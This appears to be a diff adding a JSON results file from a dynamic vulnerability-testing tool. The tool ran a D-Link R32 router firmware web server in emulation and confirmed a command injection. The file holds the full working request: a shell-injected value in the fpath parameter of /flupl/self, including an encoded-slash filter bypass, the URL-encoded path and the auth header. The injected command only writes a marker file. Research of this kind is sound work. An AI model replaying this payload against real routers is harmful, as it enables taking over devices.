@@ -1,0 +1,100 @@
+{
+  "counts": {
+    "crash": 0,
+    "no-crash": 0,
+    "no-listener": 0,
+    "not-run": 0,
+    "env-broken": 0,
+    "exec-confirmed": 1
+  },
+  "verdicts": {
+    "dynamic_confirmed": 1,
+    "dynamic_crash": 0,
+    "dynamic_unverified": 0,
+    "dynamic_no_crash": 0
+  },
+  "chains": 1,
+  "positive": 1,
+  "control": {
+    "status": "no-crash",
+    "exit": 0,
+    "signal": "",
+    "elapsed": 0.8,
+    "resp": "HTTP/1.1 303 See Other\r\nContent-Type: text/html\r\nLocation: \r\nContent-Length: 18446744073709551615\r\nKeep-Alive: timeout=10, max=32\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: SAMEORIGIN\r\nX-XSS-Protection: 1; mode=block\r\nConnection: Keep-Alive\r\n\r\n<BODY><HEAD><TITLE>303 See Other</TITLE></HEAD>\n",
+    "resp_len": 341,
+    "runtime": "chroot+qemu-aarch64",
+    "stderr": ""
+  },
+  "env_broken": false,
+  "note": "no-listener 与 no-crash 分开统计；no-crash 不等于没有漏洞",
+  "schema": "mango-dynamic/1",
+  "results": [
+    {
+      "chain_index": 0,
+      "function": "sub_41B470",
+      "address": "0x41b470",
+      "endpoint": "/flupl/self",
+      "source": "action_parameter",
+      "source_param": "fpath",
+      "sink": "system",
+      "sink_category": "ci",
+      "via": "(const char *)v37",
+      "verdict": "dynamic_confirmed",
+      "rows": [
+        {
+          "req": {
+            "function": "sub_41B470",
+            "sink": "system",
+            "sink_category": "ci",
+            "param": "fpath",
+            "value": "x;echo R32_DYN_OK > $(printf \\\\057)tmp$(printf \\\\057)www3$(printf \\\\057)r32_self_dyn_proof",
+            "path": "/flupl/self?rd=%2F&query_type=edit&fpath=x%3Becho+R32_DYN_OK+%3E+%24%28printf+%5C%5C057%29tmp%24%28printf+%5C%5C057%29www3%24%28printf+%5C%5C057%29r32_self_dyn_proof&fcontent=x",
+            "method": "GET",
+            "host": "127.0.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "127.0.0.1:80",
+              "API-ACTION": "self",
+              "API-AUTH": "4C9BB09F30E85721C9437966E7C2ED424C38126436E9E058766FE9C858BB35A3 1797852924320",
+              "Connection": "close"
+            },
+            "body": "",
+            "channel": "action_param",
+            "desc": "action_param fpath 塞 90 字节 命令注入"
+          },
+          "result": {
+            "status": "exec-confirmed",
+            "exit": 0,
+            "signal": "",
+            "elapsed": 2.2,
+            "resp": "HTTP/1.1 303 See Other\r\nContent-Type: text/html\r\nLocation: /\r\nContent-Length: 18446744073709551615\r\nKeep-Alive: timeout=10, max=32\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: SAMEORIGIN\r\nX-XSS-Protection: 1; mode=block\r\nConnection: Keep-Alive\r\n\r\n<BODY><HEAD><TITLE>303 See Other</TITLE></HEAD>",
+            "resp_len": 342,
+            "runtime": "chroot+qemu-aarch64",
+            "stderr": "",
+            "effect": "R32_DYN_OK\n"
+          }
+        }
+      ]
+    }
+  ],
+  "skipped": [],
+  "measurements": {
+    "arch": "aarch64",
+    "runtime": "chroot+qemu-aarch64",
+    "binary": "/home/vboxuser/cross-fw/dlink-r32/rootfs/usr/bin/httpd",
+    "binary_sha256": "2a453738349ada7989b64307a7b1ccde620c5ca30f632b6984a0af9f8d314119",
+    "port": 80,
+    "dry_run": false,
+    "max_payloads": 6,
+    "timeout": 4.0,
+    "cmd": "echo R32_DYN_OK > /tmp/www3/r32_self_dyn_proof",
+    "check": "/tmp/www3/r32_self_dyn_proof",
+    "one_shot": false,
+    "retry_on_error": false,
+    "rootfs": "/home/vboxuser/cross-fw/dlink-r32/rootfs",
+    "host": "127.0.0.1",
+    "bootstrap_path": null
+  },
+  "generated_at": 1797852926.7964492,
+  "binary": "/home/vboxuser/cross-fw/dlink-r32/rootfs/usr/bin/httpd"
+}
